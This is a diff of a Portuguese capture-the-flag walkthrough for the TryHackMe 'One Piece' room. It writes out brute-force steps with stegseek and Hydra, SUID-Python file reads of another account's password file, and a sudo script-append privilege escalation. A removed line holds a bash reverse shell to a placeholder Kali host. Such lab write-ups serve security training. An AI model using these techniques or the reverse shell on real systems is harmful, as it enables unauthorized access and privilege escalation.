@@ -1,6 +1,6 @@
 # One Piece
 
-- Sala: [TryHackMe — One Piece](https://tryhackme.com/room/ctfonepiece65)
+- Sala: [TryHackMe - One Piece](https://tryhackme.com/room/ctfonepiece65)
 - Categoria: exploração web e sistemas
 - Técnicas: FTP anônimo, esteganografia, enumeração web, cookies, decodificação e escalada local.
 
@@ -16,23 +16,33 @@ gobuster dir -u http://<IP> -w LogPose.txt -x php,html,txt
 
 Na ilha descoberta, inspecione CSS, metadados da imagem apontada (`exiftool`) e cadeias em arquivos de imagem (`strings`); a pista real para a próxima ilha está nessa sequência.
 
-Na ilha dos bolos, observe o cookie e a mensagem da página. Envie um POST com o cookie `cookie=CakeForYou` e o campo `text_input=cake` ao caminho encontrado; a resposta traz o segundo Poneglyph. Na ilha seguinte, leia o JavaScript do jogo Brain Teaser para achar o próximo Log Pose. A imagem de Kaido contém credenciais em esteganografia; teste a senha com `stegseek kaido.jpeg /usr/share/wordlists/rockyou.txt` antes de autenticar no formulário. Se precisar testar as credenciais encontradas, use Hydra com os nomes dos campos reais do formulário. O último Poneglyph está em um caminho cuja grafia é sugerida literalmente como localização “não especificada”.
+Na ilha dos bolos, observe o cookie e a mensagem da página. Envie um POST com o cookie `cookie=CakeForYou` e o campo `text_input=cake` ao caminho encontrado; a resposta traz o segundo Poneglyph. Na ilha seguinte, leia o JavaScript do jogo Brain Teaser para achar o próximo Log Pose. A imagem de Kaido contém um nome de usuário em esteganografia; teste as senhas do `rockyou.txt` com `stegseek kaido.jpeg /usr/share/wordlists/rockyou.txt` para extraí-lo. Use Hydra no formulário da ilha para testar a senha desse usuário, conferindo os nomes dos campos e a mensagem de falha no HTML. A autenticação entrega o terceiro Poneglyph. O último está no caminho `/unspecified`, indicado literalmente pela pista da sala.
 
-Reúna os quatro textos na ordem da jornada e decodifique em camadas: Base32, Morse, binário, hexadecimal, Base58 e Base64. O resultado fornece credenciais SSH. Não inclua os Poneglyphs nem as credenciais no guia publicado.
+Salve somente o conteúdo codificado de cada Poneglyph em `road1.txt` até `road4.txt`, na ordem em que surgem: FTP/esteganografia, ilha dos bolos, autenticação na ilha de Kaido e `/unspecified`. O [decodificador auxiliar](scripts/one_piece_decode.py) aplica Base32, Morse, binário, hexadecimal, Base58 e Base64 e fornece as credenciais SSH:
+
+```bash
+python3 scripts/one_piece_decode.py road1.txt road2.txt road3.txt road4.txt
+```
 
 ## Laugh Tale e privilégio
 
-Entre por SSH e leia `~/laugh_tale.txt`. Enumere SUID com `find / -perm -4000 -type f 2>/dev/null`; há um interpretador Python personalizado com SUID de outra conta. Sua opção `-c` permite executar `os.execl('/bin/sh','sh','-p')` e obter uma shell com o UID efetivo. Leia `luffy_vs_teach.txt` no diretório pessoal dessa segunda conta para responder à pergunta sobre a luta; a senha em `.password.txt` permite trocar de usuário com `su`.
-
-Nessa conta, `sudo -l` indica permissão para `/usr/local/bin/less`. Verifique o arquivo com `file`, `ls -l` e `lsattr`: o nome imita o paginador, mas é um script gravável apenas por anexação. Acrescente ao final um comando que devolva uma shell para a Kali local, inicie o listener e execute o script com `sudo`:
+Entre por SSH e leia `~/laugh_tale.txt`. Enumere SUID com `find / -perm -4000 -type f 2>/dev/null`; `/usr/bin/gomugomunooo_king_kobraaa` é um interpretador Python personalizado com SUID da conta `teach`. Sua opção `-c` permite ler arquivos dessa conta com o UID efetivo, sem depender de uma shell interativa:
 
 ```bash
-echo 'bash -i >& /dev/tcp/<IP_KALI>/4455 0>&1' >> /usr/local/bin/less
-# Em outro terminal da Kali: nc -lvnp 4455
+/usr/bin/gomugomunooo_king_kobraaa -c "print(open('/home/teach/luffy_vs_teach.txt').read())"
+/usr/bin/gomugomunooo_king_kobraaa -c "print(open('/home/teach/.password.txt').read())"
+```
+
+O primeiro arquivo responde à pergunta sobre a luta; a senha do segundo permite trocar para `teach` com `su`.
+
+Nessa conta, `sudo -l` indica permissão para `/usr/local/bin/less`. Verifique o arquivo com `file`, `ls -l` e `lsattr`: o nome imita o paginador, mas é um script que aceita anexação. Acrescente a leitura do arquivo do tesouro ao final e execute o script com `sudo`:
+
+```bash
+printf '\ncat /usr/share/mysterious/on3_p1ec3.txt\n' >> /usr/local/bin/less
 sudo /usr/local/bin/less
 ```
 
-Na shell recebida, confirme `id` e leia o arquivo do tesouro em `/usr/share/mysterious/`. Substitua o IP de callback pelo endereço da sua VPN; o destino deve ser alcançável pela VM. O atributo de anexação impede substituir o conteúdo anterior do script, mas permite adicionar a linha executada pelo `sudo`.
+O atributo de anexação impede substituir o conteúdo anterior do script, mas permite adicionar a linha executada pelo `sudo`. O arquivo do tesouro contém a resposta final.
 
 Confirme as respostas na plataforma e encerre a Lab Machine. Compare a sequência de exploração com a [análise técnica da sala](https://mhdomer.github.io/posts/TryHackMe-One-Piece-Walkthrough/) e, para a escalada final, com o [write-up do autor](https://medium.com/@1Frey/thm-official-write-up-one-piece-d4dc97a7b63e).
 
@@ -46,56 +56,60 @@ Resposta: sem entrada; clique em **Check**.
 
 No FTP anônimo, use `ls -al` para revelar a árvore oculta. O nome do diretório que contém a imagem do primeiro Poneglyph é o valor pedido. Confirme a imagem baixada com `steghide extract -sf <IMAGEM>`; a extração dispensa senha.
 
-Resposta: Pendente de conferência na instância.
+Resposta: `The...`
 
 ## Tarefa 2, pergunta 2 - What is the name of the 1st pirate you meet navigating the Apache Sea?
 
 Decodifique o comentário Base32 no HTML inicial, enumere com a lista Log Pose e abra o primeiro caminho de ilha encontrado. Leia o título, o texto visível e o HTML da página; anote o primeiro pirata apresentado ali.
 
-Resposta: Pendente de conferência na instância.
+Resposta: `Don...`
 
 ## Tarefa 2, pergunta 3 - What is the name of the 2nd island you reach navigating the Apache Sea?
 
 Siga o Log Pose da primeira ilha. Se a pista estiver em imagem, confira CSS, metadados com `exiftool` e cadeias com `strings`. Abra o caminho resultante e leia o nome da segunda ilha no título da página.
 
-Resposta: Pendente de conferência na instância.
+Resposta: `Who...`
 
 ## Tarefa 2, pergunta 4 - What is the name of the friend you meet navigating the Apache Sea?
 
-Na ilha dos bolos, compare o texto da página com o cookie recebido. Faça o POST com `cookie=CakeForYou` e `text_input=cake` no caminho indicado; a resposta apresenta o personagem encontrado e o segundo Poneglyph. Registre o nome mostrado pela aplicação.
+Na ilha dos bolos, compare o texto da página com o cookie recebido. Faça o POST abaixo; a resposta apresenta o personagem encontrado e o segundo Poneglyph. Registre o nome mostrado pela aplicação e salve somente o trecho codificado do Poneglyph em `road2.txt`.
 
-Resposta: Pendente de conferência na instância.
+```bash
+curl -s -b 'cookie=CakeForYou' -d 'text_input=cake' 'http://<IP>/wh0l3_c4k3.php'
+```
+
+Resposta: `Bug...`
 
 ## Tarefa 2, pergunta 5 - What is the name of the 2nd Emperor you meet navigating the Apache Sea?
 
-Leia o JavaScript de **Brain Teaser** para obter o próximo Log Pose. Abra a ilha indicada e confira o texto e a imagem do imperador antes de extrair as credenciais com `stegseek`. O nome exibido nessa etapa responde à pergunta.
+Leia `/buggy_games/brain_teaser.js` para obter o próximo Log Pose. Abra a ilha indicada e confira o texto e a imagem do imperador antes de extrair o nome de usuário com `stegseek`. O nome exibido nessa etapa responde à pergunta.
 
-Resposta: Pendente de conferência na instância.
+Resposta: `Kai...`
 
 ## Tarefa 2, pergunta 6 - What is the hidden message of the 4 Road Poneglyphs?
 
-Encontre o último Poneglyph no caminho cuja grafia é sugerida como localização “não especificada”. Junte os quatro textos na ordem da jornada e decodifique Base32, Morse, binário, hexadecimal, Base58 e Base64. Confira a saída de cada camada antes de aplicar a próxima; a mensagem final fornece as credenciais SSH.
+Após autenticar na ilha de Kaido, salve o terceiro Poneglyph em `road3.txt`. Busque o quarto em `/unspecified` e salve seu conteúdo codificado em `road4.txt`. O primeiro Poneglyph, extraído da imagem do FTP, deve estar em `road1.txt`. Execute o [decodificador](scripts/one_piece_decode.py) na ordem indicada acima; a mensagem final fornece as credenciais SSH.
 
-Resposta: Pendente de conferência na instância.
+Resposta: `M0n...`
 
 ## Tarefa 3, pergunta 1 - Who is on Laugh Tale at the same time as Luffy?
 
 Entre por SSH com as credenciais decodificadas e leia `~/laugh_tale.txt`. O arquivo identifica quem está junto de Luffy; use o nome do texto, em vez de deduzir pela história do anime.
 
-Resposta: Pendente de conferência na instância.
+Resposta: `Mar...`
 
 ## Tarefa 3, pergunta 2 - What allowed Luffy to win the fight?
 
 Use o interpretador Python SUID encontrado pela enumeração para acessar a conta intermediária. Leia `luffy_vs_teach.txt` no diretório pessoal dessa conta e extraia a razão da vitória descrita na frase.
 
-Resposta: Pendente de conferência na instância.
+Resposta: `Wil...`
 
 ## Tarefa 3, pergunta 3 - What is the One Piece?
 
-Depois de usar a senha de `.password.txt` e a regra `sudo` do script `/usr/local/bin/less` conforme o procedimento acima, confirme `id` na shell obtida. Leia o arquivo do tesouro em `/usr/share/mysterious/` e envie exatamente seu conteúdo. Encerre a Lab Machine ao terminar.
+Depois de usar a senha de `.password.txt` e a regra `sudo` do script `/usr/local/bin/less` conforme o procedimento acima, leia o arquivo do tesouro e envie exatamente seu conteúdo. Encerre a Lab Machine ao terminar.
 
-Resposta: Pendente de conferência na instância.
+Resposta: `S3c...`
 
 ## Arquivos auxiliares
 
-Este guia não requer arquivos auxiliares; os comandos estão no próprio texto.
+- [one_piece_decode.py](scripts/one_piece_decode.py): junta os quatro Poneglyphs e decodifica as seis camadas até a mensagem usada no SSH.
